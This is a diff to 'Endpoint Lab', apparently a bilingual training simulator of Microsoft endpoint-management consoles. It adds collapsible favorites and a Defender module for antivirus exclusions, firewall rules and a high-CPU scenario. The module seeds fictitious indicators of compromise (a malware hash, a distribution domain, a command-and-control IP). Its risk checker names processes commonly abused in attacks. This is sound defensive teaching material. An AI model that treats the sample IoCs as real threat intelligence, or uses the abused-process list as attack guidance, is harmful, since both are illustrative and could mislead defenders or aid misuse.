@@ -3,7 +3,7 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Endpoint Lab v2.4.0 — simulador de gestão de endpoints</title>
+<title>Endpoint Lab v2.6.1 — simulador de gestão de endpoints</title>
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&family=JetBrains+Mono:wght@400;500&display=swap" rel="stylesheet">
 <style>
@@ -1814,7 +1814,16 @@ render();
 
 <style>
 /* ===== v1.5 · Favoritos no menu lateral ===== */
-.favs{width:100%;padding:0 0 8px;margin-bottom:6px;border-bottom:1px solid var(--line)}
+.favs{width:100%;padding:0 0 4px;margin:4px 0 6px;border-bottom:1px solid var(--line)}
+.favhd{display:flex;align-items:center;gap:8px;width:100%;box-sizing:border-box;border:0;background:transparent;padding:8px 10px;font:inherit;font-weight:600;font-size:13px;color:var(--text);cursor:pointer;border-radius:6px;text-align:left}
+.favhd:hover{background:rgba(0,0,0,.05)}
+.favhd:focus-visible{outline:2px solid var(--pri);outline-offset:1px}
+.favhd .fst{width:14px;height:14px;color:#b36b00;flex:0 0 auto}
+.favhd .fct{margin-left:auto;font-weight:400;color:var(--muted);font-size:12px}
+.favhd .fch{width:14px;height:14px;flex:0 0 auto;color:var(--muted);transition:transform .15s}
+.favhd[aria-expanded=true] .fch{transform:rotate(90deg)}
+@media (prefers-reduced-motion:reduce){.favhd .fch{transition:none}}
+.favs .favlist[hidden]{display:none}
 .favs h4{margin:4px 10px 4px;font-size:11px;letter-spacing:.06em;text-transform:uppercase;color:var(--muted);display:flex;align-items:center;gap:6px}
 .favs h4 svg{width:13px;height:13px;color:#b36b00}
 .favs a small{display:block;font-size:11px;font-weight:400;color:var(--muted);line-height:1.2}
@@ -1841,6 +1850,7 @@ const STAR_F=STAR_O.replace('fill="none"','fill="currentColor"');
 const clean=s=>(s||'').replace(/\s+/g,' ').trim();
 const txt=(m)=>m?(m[lang]||m.pt||m.en||''):'';
 const idx=h=>F.findIndex(x=>x.h===h);
+const OKEY='endpointlab.favopen';let OPEN=false;try{OPEN=localStorage.getItem(OKEY)==='1'}catch(e){}
 
 /* contêiner da seção Favoritos: logo abaixo da marca, acima do menu */
 const subEl=document.getElementById('sub');
@@ -1852,12 +1862,17 @@ function buildFavs(){
   box.remove();
   if(!F.length){box.innerHTML='';subEl.hidden=!subEl.firstElementChild;return}
   const cur=location.hash||'#home';
-  box.innerHTML='<h4>'+STAR_F+'<span>'+L('Favoritos','Favorites')+'</span></h4>'+F.map(x=>{
+  const CH='<svg class="fch" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M9 6l6 6-6 6"/></svg>';
+  box.innerHTML='<button type="button" class="favhd" aria-expanded="'+(OPEN?'true':'false')+'" aria-controls="favlist">'+STAR_F.replace('<svg','<svg class="fst"')+'<span>'+L('Favoritos','Favorites')+'</span><span class="fct">'+F.length+'</span>'+CH+'</button><div class="favlist" id="favlist"'+(OPEN?'':' hidden')+'>'+F.map(x=>{
     const t=txt(x.lbl)||x.h,p=txt(x.par);
     return '<div class="favrow"><a href="'+esc(x.h)+'" class="'+(cur===x.h?'on':'')+'" title="'+esc(p?p+' › '+t:t)+'">'+(x.ic||'')+'<span>'+esc(t)+(p?'<small>'+esc(p)+'</small>':'')+'</span></a>'
       +'<button type="button" class="favbtn" data-h="'+esc(x.h)+'" aria-pressed="true" aria-label="'+esc(lblT(true,t))+'" title="'+esc(lblT(true,t))+'">'+STAR_F+'</button></div>';
-  }).join('');
-  subEl.insertBefore(box,subEl.firstChild);subEl.hidden=false;
+  }).join('')+'</div>';
+  /* posição: logo abaixo do 2º item do submenu (no Defender, abaixo de "Inventário de dispositivos") */
+  const rows=[].filter.call(subEl.children,c=>c.classList&&c.classList.contains('favrow'));
+  const ref=rows[1]||rows[0]||null;
+  if(ref)subEl.insertBefore(box,ref.nextSibling);else subEl.insertBefore(box,subEl.firstChild);
+  subEl.hidden=false;
 }
 
 /* estado visual das estrelas dos itens (sem refazer a tela) */
@@ -1899,7 +1914,8 @@ function decorate(){
 }
 
 /* remover pela própria seção Favoritos */
-box.addEventListener('click',e=>{const b=e.target.closest('.favbtn');if(!b)return;e.preventDefault();e.stopPropagation();
+box.addEventListener('click',e=>{const hd=e.target.closest('.favhd');if(hd){OPEN=!OPEN;try{localStorage.setItem(OKEY,OPEN?'1':'0')}catch(x){}hd.setAttribute('aria-expanded',OPEN?'true':'false');const ls=document.getElementById('favlist');if(ls)ls.hidden=!OPEN;return}
+  const b=e.target.closest('.favbtn');if(!b)return;e.preventDefault();e.stopPropagation();
   const i=idx(b.dataset.h);if(i<0)return;F.splice(i,1);persist();buildFavs();syncStars();toast(L('Removido dos favoritos.','Removed from favorites.'))});
 
 const _render=render;
@@ -2661,12 +2677,12 @@ render=function(){
     const h=(location.hash||'#entra').slice(1).split('/');const cur=ENAV.find(n=>n[0]==='entra/'+(h[1]==='user'?'users':h[1]));
     let c=[['entra','Entra ID']];if(cur&&h[1])c.push([cur[0],cur[2]().replace(/ ·.*$/,'')]);if(h[1]==='user'){const u=userOf(h[2]);if(u)c.push([location.hash.slice(1),u.name])}
     $('crumb').innerHTML=crumbs(c)}
-  $('ghTtl').innerHTML='Endpoint Lab <small>'+(e?'Entra ID':'Intune')+' · '+L('simulação','simulation')+' · v2.4.0</small>';
+  $('ghTtl').innerHTML='Endpoint Lab <small>'+(e?'Entra ID':'Intune')+' · '+L('simulação','simulation')+' · v2.6.1</small>';
   $('ghTtl').setAttribute('href',e?'#entra':'#home');
   $('ghWho').textContent=ME;
   $('gsIn').placeholder=L('Pesquisar usuários, dispositivos…','Search users, devices…');
   $('wfBtn').setAttribute('aria-label',L('Trocar de portal','Switch portal'));
-  document.title='Endpoint Lab v2.4.0 — '+(e?'Entra ID':'Intune')+' · '+L('simulador de gestão de endpoints','endpoint management simulator');
+  document.title='Endpoint Lab v2.6.1 — '+(e?'Entra ID':'Intune')+' · '+L('simulador de gestão de endpoints','endpoint management simulator');
 };
 
 /* ---------- tema Portal (padrão na primeira abertura da v2) ---------- */
@@ -3065,9 +3081,9 @@ render=function(){
     $('nav').innerHTML=ANAV.map(n=>{const on=n[0]==='azure'?h==='azure':h===n[0]||h.indexOf(n[0]+'/')===0;return '<a href="#'+n[0]+'" class="'+(on?'on':'')+'" title="'+esc(n[2]())+'">'+IC[n[1]]+'<span>'+n[2]()+'</span></a>'}).join('');
     $('sub').innerHTML='';$('sub').hidden=true;
     const nm=(ANAV.find(n=>n[0]===h)||[])[2];$('crumb').innerHTML=crumbs([['azure','Azure']].concat(nm&&h!=='azure'?[[h,nm()]]:[]));
-    $('ghTtl').innerHTML='Endpoint Lab <small>Azure · '+L('simulação','simulation')+' · v2.4.0</small>';$('ghTtl').setAttribute('href','#azure');
-    document.title='Endpoint Lab v2.4.0 — Azure · '+L('simulador de gestão de endpoints','endpoint management simulator');
-  }else{$('ghTtl').innerHTML=$('ghTtl').innerHTML.replace('v2.1.0','v2.4.0');document.title=document.title.replace('v2.1.0','v2.4.0')}
+    $('ghTtl').innerHTML='Endpoint Lab <small>Azure · '+L('simulação','simulation')+' · v2.6.1</small>';$('ghTtl').setAttribute('href','#azure');
+    document.title='Endpoint Lab v2.6.1 — Azure · '+L('simulador de gestão de endpoints','endpoint management simulator');
+  }else{$('ghTtl').innerHTML=$('ghTtl').innerHTML.replace('v2.1.0','v2.6.1');document.title=document.title.replace('v2.1.0','v2.6.1')}
   if(!inEntra()&&!inAzure()&&$('nav')&&!$('nav').querySelector('[data-ca]')){
     const x=[['entra/ca','def',L('Acesso condicional','Conditional Access')],['entra','user','Entra ID'],['azure','tenant','Azure']];
     $('nav').insertAdjacentHTML('beforeend','<div style="height:1px;background:var(--line);margin:8px 10px"></div>'+x.map(n=>'<a href="#'+n[0]+'" data-ca="1" title="'+esc(n[2])+'">'+IC[n[1]]+'<span>'+n[2]+'</span></a>').join(''));
@@ -3200,6 +3216,669 @@ const _r=render;
 render=function(){_r.apply(this,arguments);if(S.users.map(enrich).some(Boolean)){save();_r.apply(this,arguments)}};
 render();
 })();
+</script>
+
+<script>
+/* ===== v2.5 · Defender: exclusões do antivírus, indicadores (IoC), firewall e cenário "servidor com CPU alta" ===== */
+(function(){
+const SRV='srv1',DELAY=2500;
+const SAMPLES=[
+  {id:'f1',name:'LabInventario.exe',path:'C:\\LabInventario\\LabInventario.exe',det:true,note:'Falso positivo (detecção genérica)'},
+  {id:'f2',name:'LabBackupAgent.exe',path:'D:\\LabBackup\\LabBackupAgent.exe',det:false,note:'Agente de backup (confiável)'},
+  {id:'f3',name:'invoice-2026.exe',path:'C:\\Users\\Public\\Downloads\\invoice-2026.exe',det:true,note:'Malware fictício'}
+];
+const sha=s=>{let o='';for(let i=0;o.length<64;i++)o+=Math.floor(H(s+'#'+i)*4294967296).toString(16).padStart(8,'0');return o.slice(0,64)};
+SAMPLES.forEach(f=>f.hash=sha(f.name));
+const grpName=a=>a==='SRV'?L('Servidores de arquivos (lab)','File servers (lab)'):L('Todos os dispositivos','All devices');
+const onDev=(a,id)=>a==='ALL'||(a==='SRV'&&id===SRV);
+const srvDev=()=>({id:SRV,name:'LAB-SRV-ARQ01',os:'Windows',ver:'Windows Server 2022 (20348.2700)',ip:'10.20.0.15',tags:['Servidor','Arquivos'],last:Date.now()-5*60000,intune:false});
+
+/* ---------- estado ---------- */
+function seed6(){
+  const t=Date.now();
+  const P={
+    av:[{id:'avp1',name:'AV · Exclusões · Servidores de arquivos',assign:'SRV',merge:'no',created:t-9*DAY,
+      paths:[{id:'x1',v:'C:\\LabInventario\\Cache\\',note:L('Cache do inventário','Inventory cache'),at:t-9*DAY}],exts:[],procs:[]}],
+    ioc:[
+      {id:'i1',type:'file',val:SAMPLES[2].hash,name:'invoice-2026.exe',action:'blockrem',scope:'ALL',exp:null,desc:'Malware fictício do laboratório',alert:true,at:t-6*DAY},
+      {id:'i2',type:'domain',val:'malware-demo.example',name:'malware-demo.example',action:'block',scope:'ALL',exp:null,desc:'Domínio de distribuição (fictício)',alert:true,at:t-5*DAY},
+      {id:'i3',type:'ip',val:'203.0.113.50',name:'203.0.113.50',action:'block',scope:'ALL',exp:t+25*DAY,desc:'IP de comando e controle (fictício)',alert:true,at:t-3*DAY},
+      {id:'i4',type:'cert',val:'CN=Lab Signer Demo',name:'CN=Lab Signer Demo',action:'audit',scope:'ALL',exp:null,desc:'Somente auditoria',alert:false,at:t-2*DAY}
+    ],
+    fw:[
+      {id:'fw1',name:'FW · Servidores de arquivos',assign:'SRV',st:{s:'ok',at:t-4*DAY},rules:[
+        {id:'r1',name:'Permitir SMB da rede interna',dir:'in',action:'allow',proto:'tcp',lport:'445',rport:'',raddr:'10.20.0.0/16',app:'',on:true},
+        {id:'r2',name:'Permitir RDP da sub-rede de TI',dir:'in',action:'allow',proto:'tcp',lport:'3389',rport:'',raddr:'10.20.5.0/24',app:'',on:true},
+        {id:'r3',name:'Bloquear Telnet de saída',dir:'out',action:'block',proto:'tcp',lport:'',rport:'23',raddr:'',app:'',on:true}]},
+      {id:'fw2',name:'FW · Teste (exemplo com erro)',assign:'SRV',st:{s:'fail',at:t-1*DAY},rules:[
+        {id:'r4',name:'Permitir HTTPS de saída',dir:'out',action:'allow',proto:'tcp',lport:'',rport:'443',raddr:'',app:'',on:true},
+        {id:'r5',name:'Bloquear porta inválida',dir:'in',action:'block',proto:'tcp',lport:'99999',rport:'',raddr:'',app:'',on:true},
+        {id:'r6',name:'Permitir DNS de saída',dir:'out',action:'allow',proto:'udp',lport:'',rport:'53',raddr:'',app:'',on:true}]}
+    ],
+    ev:{f:'f1',d:'SRV'},
+    hist:[]
+  };
+  return P;
+}
+function ens6(){if(!S.p6||!S.p6.av){S.p6=seed6();S.p6.hist=[Object.assign({t:Date.now()-3*3600000},load())]}return S.p6}
+const P6=()=>ens6();
+
+/* ---------- correspondência de exclusões ---------- */
+const SYSV={'%systemroot%':'C:\\Windows','%windir%':'C:\\Windows','%programfiles%':'C:\\Program Files','%programdata%':'C:\\ProgramData','%systemdrive%':'C:'};
+const norm=s=>{let x=String(s||'').trim().toLowerCase().replace(/\//g,'\\');Object.keys(SYSV).forEach(k=>{x=x.split(k).join(SYSV[k].toLowerCase())});return x};
+const rx=g=>new RegExp('^'+g.replace(/[.+^${}()|[\]]/g,'\\$&').replace(/\*/g,'.*').replace(/\?/g,'.')+'$');
+function pathCovers(p,path){
+  p=norm(p);path=norm(path);if(!p)return false;
+  if(/(\\\*|\\)$/.test(p)){const f=p.replace(/(\\\*|\\)$/,'');return path===f||path.startsWith(f+'\\')}
+  if(/[*?]/.test(p))return rx(p).test(path)||rx(p+'\\*').test(path);
+  return path===p||path.startsWith(p+'\\');
+}
+function procMatches(p,name,full){p=norm(p);if(!p)return false;if(p.includes('\\'))return /[*?]/.test(p)?rx(p).test(norm(full)):p===norm(full);return /[*?]/.test(p)?rx(p).test(name.toLowerCase()):p===name.toLowerCase()}
+function effExcl(dev){
+  const o={paths:[],exts:[],procs:[]};
+  P6().av.forEach(p=>{if(!onDev(p.assign,dev))return;p.paths.forEach(x=>o.paths.push(x.v));p.exts.forEach(x=>o.exts.push(String(x.v).toLowerCase().replace(/^\./,'')));p.procs.forEach(x=>o.procs.push(x.v))});
+  return o;
+}
+/* ---------- riscos ---------- */
+const BAD_EXT=['exe','dll','ps1','bat','cmd','js','vbs','msi','scr','com','hta','jar','wsf'];
+const BAD_PROC=['powershell.exe','pwsh.exe','cmd.exe','wscript.exe','cscript.exe','mshta.exe','rundll32.exe','regsvr32.exe','svchost.exe','explorer.exe'];
+function risk(kind,v){
+  const x=norm(v);
+  if(kind==='paths'){
+    if(!x)return {l:'bad',m:L('Valor vazio.','Empty value.')};
+    if(/^[a-z]:\\?\*?$/.test(x)||x==='*'||x==='\\*')return {l:'bad',m:L('Exclui o disco inteiro: nada nele será verificado.','Excludes the whole drive: nothing on it gets scanned.')};
+    if(/^c:\\(windows|users|program files|programdata)\\?(\*)?$/.test(x))return {l:'bad',m:L('Pasta do sistema ou de usuários: alvo comum de abuso.','System or user folder: a common abuse target.')};
+    if(/\*\.(exe|dll|ps1|bat|cmd|js|vbs)$/.test(x))return {l:'bad',m:L('Exclui todo executável/script naquele local.','Excludes every executable/script there.')};
+    if(/%(userprofile|appdata|localappdata|temp|tmp|homepath|username)%/.test(x))return {l:'warn',m:L('Variável de usuário: só variáveis de sistema são aceitas.','User variable: only system variables are supported.')};
+    if(/\\temp(\\|$)/.test(x))return {l:'warn',m:L('Pasta temporária: evite excluir.','Temporary folder: avoid excluding.')};
+    return {l:'ok',m:L('Escopo estreito. Prefira o caminho mais específico possível.','Narrow scope. Prefer the most specific path.')};
+  }
+  if(kind==='exts'){
+    const e=x.replace(/^\./,'');
+    if(!e)return {l:'bad',m:L('Valor vazio.','Empty value.')};
+    if(/[\\/*?:]/.test(e))return {l:'bad',m:L('Informe só a extensão, sem caminho nem curinga.','Enter only the extension, no path or wildcard.')};
+    if(BAD_EXT.includes(e))return {l:'bad',m:L('Extensão executável/script: vale em qualquer pasta do dispositivo.','Executable/script extension: applies in every folder.')};
+    return {l:'warn',m:L('Vale em qualquer local. Se possível use caminho.','Applies everywhere. Use a path if possible.')};
+  }
+  if(!x)return {l:'bad',m:L('Valor vazio.','Empty value.')};
+  if(x==='*'||x==='*.exe')return {l:'bad',m:L('Curinga amplo: todos os processos.','Broad wildcard: all processes.')};
+  const nm=x.split('\\').pop();
+  if(BAD_PROC.includes(nm))return {l:'bad',m:L('Processo genérico muito usado em ataques.','Generic process commonly abused in attacks.')};
+  return {l:'ok',m:L('Ignora só os arquivos que o processo abre (tempo real). O executável continua verificado.','Ignores only files the process opens (real time). The executable is still scanned.')};
+}
+const riskPill=r=>r.l==='bad'?pill('bad',L('Alto risco','High risk')):r.l==='warn'?pill('warn',L('Atenção','Caution')):pill('ok',L('Baixo risco','Low risk'));
+
+/* ---------- modelo de desempenho do servidor ---------- */
+function load(){
+  const ex=effExcl(SRV);
+  const ph_=ex.paths.some(p=>pathCovers(p,'D:\\Dados\\Backup\\staging\\a.bkp')),
+        pr=ex.procs.some(p=>procMatches(p,'LabBackupAgent.exe','D:\\LabBackup\\LabBackupAgent.exe')),
+        ee=ex.exts.includes('bkp'),
+        ps=ex.paths.some(p=>pathCovers(p,'D:\\Dados\\Compartilhado\\a.docx'));
+  let s1=49,s2=13,s3=7;
+  if(ph_||pr)s1=0;else if(ee)s1=49*.2;
+  if(ph_)s2=0;else if(ee)s2=13*.2;
+  if(ps)s3=0;
+  const ms=Math.round(4+s1+s2+s3);
+  return {s1:Math.round(s1),s2:Math.round(s2),s3:Math.round(s3),ms,cpu:Math.min(100,ms+11)};
+}
+function markPerf(){const P=P6();P.hist.push(Object.assign({t:Date.now()+DELAY},load()));P.hist.sort((a,b)=>a.t-b.t);P.hist=P.hist.slice(-40)}
+const perfNow=()=>{const h=P6().hist,n=Date.now();let c=h[0];h.forEach(e=>{if(e.t<=n)c=e});return c};
+function chart(){
+  const h=P6().hist,n=Date.now(),W=640,Ht=170,pts=45,step=60000;
+  const ser=k=>{const a=[];for(let i=pts-1;i>=0;i--){const t=n-i*step;let c=h[0];h.forEach(e=>{if(e.t<=t)c=e});const noise=(H(k+Math.floor(t/step))-.5)*(k==='cpu'?5:4);a.push(Math.max(1,Math.min(100,c[k]+noise)))}return a};
+  const X=i=>40+i*(W-60)/(pts-1),Y=v=>10+(100-v)*(Ht-30)/100;
+  const line=(a,c)=>'<polyline fill="none" stroke="'+c+'" stroke-width="2.2" stroke-linejoin="round" points="'+a.map((v,i)=>X(i).toFixed(1)+','+Y(v).toFixed(1)).join(' ')+'"/>';
+  let g='';[0,25,50,75,100].forEach(v=>{g+='<line x1="40" x2="'+(W-20)+'" y1="'+Y(v)+'" y2="'+Y(v)+'" stroke="#e1dfdd"/><text x="34" y="'+(Y(v)+4)+'" font-size="11" text-anchor="end" fill="#605e5c">'+v+'%</text>'});
+  let mk='';h.forEach((e,idx)=>{if(idx===0)return;const i=(e.t-(n-(pts-1)*step))/step;if(i>0&&i<pts)mk+='<line x1="'+X(i)+'" x2="'+X(i)+'" y1="10" y2="'+(Ht-20)+'" stroke="#0f6cbd" stroke-dasharray="4 3"/><text x="'+(X(i)-4)+'" y="22" font-size="11" text-anchor="end" fill="#0f6cbd">'+L('mudança','change')+'</text>'});
+  return '<div style="overflow-x:auto"><svg viewBox="0 0 '+W+' '+Ht+'" width="100%" style="min-width:520px" role="img" aria-label="'+L('CPU do servidor nos últimos 45 minutos','Server CPU over the last 45 minutes')+'">'+g+mk+line(ser('cpu'),'#8a1f11')+line(ser('ms'),'#0f6cbd')+
+    '<text x="40" y="'+(Ht-3)+'" font-size="11" fill="#605e5c">-45 min</text><text x="'+(W-20)+'" y="'+(Ht-3)+'" font-size="11" text-anchor="end" fill="#605e5c">'+L('agora','now')+'</text></svg></div>'+
+    '<div class="chips" style="margin-top:6px"><span style="color:#8a1f11;font-weight:600">━ '+L('CPU total do servidor','Total server CPU')+'</span> <span style="color:#0f6cbd;font-weight:600">━ '+L('Antimalware Service Executable (MsMpEng.exe)','Antimalware Service Executable (MsMpEng.exe)')+'</span></div>';
+}
+function perfPage(id){
+  const d=mdeDev(id);if(!d)return '<p>'+L('Dispositivo não encontrado.','Device not found.')+'</p>';
+  if(id!==SRV){const ms=Math.round(2+H(id+'ms')*4);return ph(L('Desempenho do antivírus','Antivirus performance'),esc(d.name))+'<div class="card"><p>'+L('Sem problema de desempenho: o antivírus usa cerca de ','No performance issue: the antivirus uses about ')+'<b>'+ms+'%</b> '+L('de CPU.','CPU.')+'</p><p class="muted">'+L('Para ver o cenário completo, abra o servidor LAB-SRV-ARQ01.','For the full scenario, open server LAB-SRV-ARQ01.')+'</p><a class="btn" href="#defender/perf/'+SRV+'">LAB-SRV-ARQ01</a></div>'}
+  const n=perfNow(),ex=effExcl(SRV),riskN=P6().av.reduce((a,p)=>a+(onDev(p.assign,SRV)?['paths','exts','procs'].reduce((b,k)=>b+p[k].filter(x=>risk(k,x.v).l==='bad').length,0):0),0);
+  const hi=n.cpu>=70;
+  const src=[[L('Antivírus em tempo real: gravações do LabBackupAgent.exe em D:\\Dados\\Backup\\staging (*.bkp)','Real-time antivirus: LabBackupAgent.exe writes to D:\\Dados\\Backup\\staging (*.bkp)'),n.s1],[L('Verificação agendada percorrendo D:\\Dados\\Backup\\staging','Scheduled scan walking D:\\Dados\\Backup\\staging'),n.s2],[L('Tráfego normal de D:\\Dados\\Compartilhado','Regular D:\\Dados\\Compartilhado traffic'),n.s3],[L('Base do serviço (inteligência, telemetria)','Service baseline (intelligence, telemetry)'),4]];
+  const hasHunt=!!window.V2X7;
+  return ph(L('Desempenho do antivírus','Antivirus performance'),esc(d.name)+' · '+esc(d.ver),'<a class="btn" href="#defender/device/'+SRV+'">'+L('Abrir o dispositivo','Open device')+'</a><a class="btn pri" href="#defender/excl/avp1">'+L('Política de exclusões','Exclusion policy')+'</a>')+
+    '<div class="note '+(hi?'bad':'')+'" style="margin-bottom:14px">'+(hi?L('<b>Alerta:</b> o antivírus está consumindo CPU demais neste servidor. Causa provável: varredura de um volume de arquivos gerado pelo agente de backup. <b>Prove antes de excluir</b>: ache o processo e o caminho, e só então crie a exclusão mais estreita.','<b>Alert:</b> the antivirus is using too much CPU on this server. Likely cause: scanning a high volume of files created by the backup agent. <b>Prove it before excluding</b>: find the process and path, then create the narrowest exclusion.'):L('Consumo normalizado: a exclusão foi aplicada. Para fechar a prova, remova a exclusão e veja o consumo subir de novo (contraprova).','Usage back to normal: the exclusion was applied. To close the proof, remove the exclusion and watch usage climb again (counter-proof).'))+' <small>('+L('dados fictícios; modelo simplificado','fictitious data; simplified model')+')</small></div>'+
+    '<div class="grid" style="margin-bottom:12px">'+[[L('CPU total','Total CPU'),n.cpu+'%'],[L('CPU do antivírus (MsMpEng.exe)','Antivirus CPU (MsMpEng.exe)'),n.ms+'%'],[L('Estado','State'),hi?L('Alto','High'):L('Normal','Normal')],[L('Exclusões de risco ativas','Active risky exclusions'),riskN]].map(k=>'<div class="card kpi"><div class="l">'+k[0]+'</div><div class="v">'+k[1]+'</div></div>').join('')+'</div>'+
+    '<div class="card" style="margin-bottom:12px"><h2 style="margin-top:0">'+L('CPU nos últimos 45 minutos','CPU over the last 45 minutes')+'</h2>'+chart()+'</div>'+
+    '<div class="card" style="margin-bottom:12px"><h2 style="margin-top:0">'+L('De onde vem a carga do antivírus','Where the antivirus load comes from')+'</h2>'+src.map(s=>'<div style="display:flex;justify-content:space-between;gap:12px;padding:8px 0;border-bottom:1px solid #e1dfdd"><span style="min-width:0;overflow-wrap:anywhere">'+s[0]+'</span><b style="flex:0 0 auto">'+s[1]+'%</b></div>').join('')+'<div class="btns" style="margin-top:10px">'+(hasHunt?'<a class="btn" href="#defender/hunting">'+L('Investigar na caça avançada','Investigate in advanced hunting')+'</a><a class="btn" href="#defender/analyzer">'+L('Analisador de desempenho','Performance analyzer')+'</a>':'')+'<a class="btn" href="#defender/excl">'+L('Ver exclusões','View exclusions')+'</a></div></div>'+
+    '<div class="card"><h2 style="margin-top:0">'+L('Exclusões ativas neste servidor','Active exclusions on this server')+'</h2><dl class="kv"><dt>'+L('Caminhos','Paths')+'</dt><dd>'+(ex.paths.length?ex.paths.map(x=>'<code>'+esc(x)+'</code>').join('<br>'):'—')+'</dd><dt>'+L('Extensões','Extensions')+'</dt><dd>'+(ex.exts.length?ex.exts.map(x=>'<code>.'+esc(x)+'</code>').join(', '):'—')+'</dd><dt>'+L('Processos','Processes')+'</dt><dd>'+(ex.procs.length?ex.procs.map(x=>'<code>'+esc(x)+'</code>').join('<br>'):'—')+'</dd></dl></div>';
+}
+function alertCard(){
+  const n=perfNow();if(n.cpu<70)return '';
+  return '<div class="note bad" style="margin-bottom:14px"><b>'+L('Alerta de desempenho','Performance alert')+':</b> LAB-SRV-ARQ01 · '+L('antivírus usando ','antivirus using ')+n.ms+'% '+L('de CPU','CPU')+' · <a href="#defender/perf/'+SRV+'">'+L('Investigar','Investigate')+'</a></div>';
+}
+
+/* ---------- navegação ---------- */
+const _sn=subNav;
+subNav=function(sec,cur){
+  const h=_sn.apply(this,arguments);if(sec!=='defender')return h;
+  const a=(r,ic,t)=>'<a href="#'+r+'" class="'+(cur===r||cur.startsWith(r+'/')?'on':'')+'">'+IC[ic]+'<span>'+t+'</span></a>';
+  return h+'<h4>'+L('Proteção do endpoint','Endpoint protection')+'</h4>'+a('defender/excl','conf',L('Antivírus · Exclusões','Antivirus · Exclusions'))+a('defender/ioc','def',L('Indicadores (IoC)','Indicators (IoC)'))+a('defender/fw','comp',L('Firewall','Firewall'))+a('defender/perf/'+SRV,'sync',L('Desempenho do antivírus','Antivirus performance'))+(window.V2NAV7?window.V2NAV7(a):'');
+};
+const _mdeDevs=mdeDevs;
+mdeDevs=function(){const l=_mdeDevs.apply(this,arguments);ens6();l.push(srvDev());return l};
+const _vd=V.defender;
+V.defender=function(sub){
+  ens6();const p=location.hash.slice(1).split('/');
+  if(sub==='excl')return p[2]?avPolicy(p[2]):avList();
+  if(sub==='ioc')return iocPage();
+  if(sub==='fw')return p[2]?fwProfile(p[2]):fwList();
+  if(sub==='perf')return perfPage(p[2]||SRV);
+  if(window.V2X7){const r=window.V2X7(sub,p);if(r!=null)return r}
+  let h=_vd.apply(this,arguments);
+  if(!sub)h=h.replace('<div class="note"',alertCard()+'<div class="note"');
+  if(sub==='device'&&p[2]){const b='<div class="note '+(p[2]===SRV&&perfNow().cpu>=70?'bad':'')+'" style="margin-bottom:12px">'+L('Desempenho do antivírus neste dispositivo: ','Antivirus performance on this device: ')+'<a href="#defender/perf/'+p[2]+'">'+L('abrir','open')+'</a></div>';h=h.replace('<div class="grid" style="margin-bottom:12px">',b+'<div class="grid" style="margin-bottom:12px">')}
+  return h;
+};
+
+/* ---------- exclusões ---------- */
+const KT={paths:()=>L('Caminhos (arquivos e pastas)','Paths (files and folders)'),exts:()=>L('Extensões de arquivo','File extensions'),procs:()=>L('Processos','Processes')};
+const KH={paths:()=>L('Ignora o arquivo ou a pasta (tempo real, agendada e manual). Aceita curingas e variáveis de sistema.','Ignores the file or folder (real-time, scheduled and manual). Wildcards and system variables allowed.'),
+  exts:()=>L('Ignora qualquer arquivo com a extensão, em qualquer pasta.','Ignores any file with the extension, in any folder.'),
+  procs:()=>L('Ignora os arquivos que o processo abre, só na proteção em tempo real. O processo em si continua sendo verificado: para excluí-lo, use caminho.','Ignores files the process opens, real-time protection only. The process itself is still scanned: to exclude it, use a path.')};
+function avList(){
+  const rows=P6().av.map(p=>'<tr class="click" data-act="go" data-arg="defender/excl/'+p.id+'"><td><b>'+esc(p.name)+'</b></td><td>'+esc(grpName(p.assign))+'</td><td>'+p.paths.length+'</td><td>'+p.exts.length+'</td><td>'+p.procs.length+'</td><td>'+fmtD(p.created)+'</td></tr>');
+  return ph(L('Antivírus · Exclusões','Antivirus · Exclusions'),L('Como no Intune: Segurança de ponto de extremidade > Antivírus > perfil "Exclusões do Microsoft Defender Antivirus".','Like Intune: Endpoint security > Antivirus > "Microsoft Defender Antivirus Exclusions" profile.'),'<button class="btn pri" type="button" data-act="avNew">'+L('Nova política','New policy')+'</button>')+
+  '<div class="note warn" style="margin-bottom:14px">'+L('<b>Exclusão reduz a proteção.</b> Use só para resolver um problema específico (desempenho ou compatibilidade), nunca "por precaução". Antes, considere um indicador personalizado.','<b>An exclusion lowers protection.</b> Use it only to fix a specific problem (performance or compatibility), never "just in case". Consider a custom indicator first.')+' <a href="https://learn.microsoft.com/defender-endpoint/microsoft-defender-antivirus-exclusions-overview" target="_blank" rel="noopener">Microsoft Learn</a></div>'+
+  table([L('Política','Policy'),L('Atribuída a','Assigned to'),L('Caminhos','Paths'),L('Extensões','Extensions'),L('Processos','Processes'),L('Criada','Created')],rows)+
+  '<div class="card" style="margin-top:14px"><h2 style="margin-top:0">'+L('Os três tipos, lado a lado','The three types, side by side')+'</h2>'+table([L('Tipo','Type'),L('O que ignora','What it ignores'),L('Pegadinha','Gotcha')],[
+    '<tr><td><b>'+L('Caminho','Path')+'</b></td><td>'+L('Arquivo ou pasta inteira','A file or a whole folder')+'</td><td>'+L('É o único que exclui o próprio executável','The only one that excludes the executable itself')+'</td></tr>',
+    '<tr><td><b>'+L('Extensão','Extension')+'</b></td><td>'+L('Todo arquivo com aquela extensão','Every file with that extension')+'</td><td>'+L('Vale no dispositivo todo, não só numa pasta','Applies on the whole device, not one folder')+'</td></tr>',
+    '<tr><td><b>'+L('Processo','Process')+'</b></td><td>'+L('Arquivos abertos por aquele processo','Files opened by that process')+'</td><td>'+L('Só tempo real; não vale para varredura agendada ou manual','Real time only; not for scheduled or manual scans')+'</td></tr>'])+'</div>';
+}
+A.avNew=()=>openModal(L('Nova política de exclusões','New exclusion policy'),'<div class="field"><label for="avN">'+L('Nome *','Name *')+'</label><input type="text" id="avN" placeholder="AV · Exclusões · …"></div><div class="field"><label for="avA">'+L('Atribuir a','Assign to')+'</label><select id="avA"><option value="SRV">'+grpName('SRV')+'</option><option value="ALL">'+grpName('ALL')+'</option></select></div><div id="mErr2" class="err" role="alert"></div>','<button class="btn" type="button" data-act="closeModal">'+L('Cancelar','Cancel')+'</button><button class="btn pri" type="button" data-act="avNewOk">'+L('Criar','Create')+'</button>');
